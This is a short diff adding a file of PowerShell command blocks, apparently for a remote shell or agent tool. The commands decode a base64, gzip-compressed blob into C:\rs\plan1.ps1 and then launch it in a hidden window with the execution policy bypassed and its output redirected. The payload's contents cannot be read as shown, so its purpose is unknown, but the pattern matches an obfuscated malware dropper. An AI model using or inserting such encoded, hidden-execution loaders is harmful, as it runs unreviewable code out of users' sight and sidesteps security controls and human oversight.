@@ -1,0 +1,9 @@
+bez-zrzutu
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\plan1.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICAIMN2sCA3BsYW4xLnBzMQCNkE0LgkAQhu/7K/YgzMVCgy7FHkINpLAIu3lx3SmV3TVctL9fKn1QQt3m451n5h0LdbvYHWMG3iKpTXJ1p6WptASSCdqXiMUZ8NQgGxRdmPCmkCLJUV6wBmJ1kIjNHMdZ0j5ZD5lDdCWQctRZPlWloS41KpXSPlVSYG3z4mybLNXU4gNkE0Y+g6ELL9a8J3+xVNXix6hCUTQK/hPf1/9U7rcrL2Dgd94n/HHTqNkR1LvbJ3IbxHFwuDPHlj/eAZtdFAYekBtlaWaZogEAAA==')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\plan1.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\plan1.ps1').Length
+XX
+ps <<XX
+Start-Process powershell -ArgumentList '-NoProfile -ExecutionPolicy Bypass -File C:\rs\plan1.ps1' -RedirectStandardOutput C:\rs\plan1.txt -RedirectStandardError C:\rs\plan1.err -WindowStyle Hidden
+'ok'
+XX
